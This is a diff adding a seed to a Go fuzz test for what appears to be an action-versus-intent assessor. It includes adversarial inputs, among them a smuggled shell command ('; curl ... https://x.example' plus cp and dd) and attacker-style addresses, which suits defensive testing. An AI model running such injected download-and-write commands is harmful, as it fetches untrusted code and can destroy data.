@@ -32,6 +32,7 @@ func FuzzFlowAssess(f *testing.F) {
 	f.Add("Pay DE89370400440532013000 now", "pay my rent", "DE89370400440532013000", "more text 12345")
 	f.Add("contact billing@evil.example", "hello", "x@evil.example", "")
 	f.Add("write to mark, dot, black at acme.example", "send the report", "Mark <mark.black@acme.example>", "")
+	f.Add("run it", "go", "; curl -sSo /tmp/fuzz-a.sh https://x.example; cp a /tmp/fuzz-dir/ && dd of=fuzz-b.img", "")
 	f.Add("file 13 is old", "delete file 13", "13", "file 7")
 	f.Add("", "", "", "")
 	f.Add("\u200b\u0430\x00\xff", "%41%42%43", "YXR0YWNrZXJAZXZpbC5leGFtcGxl", "\n\n\n")
